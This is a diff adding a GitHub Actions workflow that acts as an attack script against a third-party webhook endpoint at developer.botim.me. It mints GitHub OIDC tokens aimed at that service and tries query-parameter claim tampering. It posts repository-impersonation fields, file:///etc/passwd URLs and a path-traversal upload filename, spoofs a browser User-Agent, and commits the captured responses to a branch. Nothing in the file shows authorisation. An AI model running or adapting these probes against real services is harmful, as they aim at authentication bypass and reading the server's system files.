@@ -1,0 +1,104 @@
+name: oidc-probe3
+on:
+  push:
+    branches:
+      - oidc-probe3
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  mint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 1
+      - name: probe3
+        shell: bash
+        run: |
+          set -u
+          python3 - <<'PY'
+          import json, os, subprocess, urllib.parse
+          UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+          def sh(args, data=None):
+              p = subprocess.run(args, capture_output=True, text=True, timeout=60, input=data)
+              return p.stdout, p.stderr
+          base_url = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']
+          rtok = os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          target = 'https://developer.botim.me/console/api/p/git-webhook'
+          def mint_full(qs):
+              u = base_url + '&audience=' + urllib.parse.quote(target, safe='') + qs
+              o, e = sh(['curl','-sS','-m','15','-H','Authorization: bearer ' + rtok, u])
+              return json.loads(o)['value']
+          tok = mint_full('')
+          open('tok_valid.jwt','w').write(tok)
+          lines = []
+          # 1) extra query params on token service: do they affect claims?
+          import base64
+          def payload(t):
+              b=t.split('.')[1]; b += '='*(-len(b)%4)
+              return json.loads(base64.urlsafe_b64decode(b))
+          for name, qs in [('qs_repository','&repository=botim/foo'),
+                           ('qs_owner','&repository_owner=botim'),
+                           ('qs_ref','&ref=refs/heads/main'),
+                           ('qs_sub','&sub=repo:botim/foo:ref:refs/heads/main'),
+                           ('qs_dup_aud','&audience=botim')]:
+              try:
+                  t = mint_full(qs)
+                  p = payload(t)
+                  lines.append('=== %s\nKEYS=%s\nREPOSITORY=%s REF=%s AUD=%s SUB=%s' % (
+                      name, sorted(p.keys()), p.get('repository'), p.get('ref'), p.get('aud'), p.get('sub')))
+              except Exception as ex:
+                  lines.append('=== %s\nERR=%s' % (name, ex))
+          # 2) multipart field candidates
+          def post(name, extra, ct_json=False):
+              args = ['curl','-sk','-m','30','-X','POST','-H','User-Agent: ' + UA,
+                      '-H','Accept: */*','-F','oidc_jwt=<tok_valid.jwt'] + extra + \
+                     ['-w','\n[%{http_code} %{size_download} %{time_total}]', target]
+              o, e = sh(args)
+              lines.append('=== %s\n%s\nERR=%s' % (name, o.replace('\n','\\n')[:500], e[:150]))
+          post('base', [])
+          cands = [
+            ('payload_json1','payload={"repository":{"full_name":"botim/foo"}}'),
+            ('payload_json2','payload={"repository":{"name":"data","owner":{"login":"botim"}}}'),
+            ('repository_dot','repository.full_name=botim/foo'),
+            ('repository_bracket','repository[full_name]=botim/foo'),
+            ('repo','repo=botim/foo'),
+            ('repo_full_name','repo_full_name=botim/foo'),
+            ('full_name','full_name=botim/foo'),
+            ('github_repository','github_repository=botim/foo'),
+            ('repository_name','repository_name=botim/foo'),
+            ('owner','owner=botim'),
+            ('repo_path','repo_path=botim/foo'),
+            ('repo_url2','repo_url=file:///etc/passwd'),
+            ('clone_url','clone_url=file:///etc/passwd'),
+            ('git_url','git_url=file:///etc/passwd'),
+            ('url','url=file:///etc/passwd'),
+            ('app_id','app_id=1'),
+            ('appId','appId=1'),
+            ('event','event=push'),
+            ('body','body={"repository":{"full_name":"botim/foo"}}'),
+            ('data','data={"repository":{"full_name":"botim/foo"}}'),
+          ]
+          for n,v in cands:
+              post('f_'+n, ['-F', v])
+          # both flat repository and payload
+          post('f_repo_and_payload', ['-F','repository=botim/foo','-F','payload={"repository":{"full_name":"botim/foo"}}'])
+          # Content-Type JSON body test
+          jb = json.dumps({"oidc_jwt": tok, "repository":"botim/foo"})
+          o,e = sh(['curl','-sk','-m','30','-X','POST','-H','User-Agent: ' + UA,'-H','Accept: */*',
+                    '-H','Content-Type: application/json','-d', jb,'-w','\n[%{http_code} %{size_download} %{time_total}]', target])
+          lines.append('=== json_body\n' + o.replace('\n','\\n')[:500])
+          # token field alongside valid oidc
+          post('oidc_and_token', ['-F','token=abc'])
+          # file-name path traversal in upload filename
+          post('filename_traversal', ['-F','oidc_jwt=@tok_valid.jwt;filename=../../../../etc/passwd'])
+          open('oidc_results3.txt','w').write('\n'.join(lines))
+          print('\n'.join(lines)[:3000])
+          PY
+          git config user.email "oidc-bot@example.com"
+          git config user.name "oidc-bot"
+          git checkout -B oidc-results3
+          git add -A
+          git commit -m "oidc probe3 results" || true
+          git push -f origin HEAD:oidc-results3
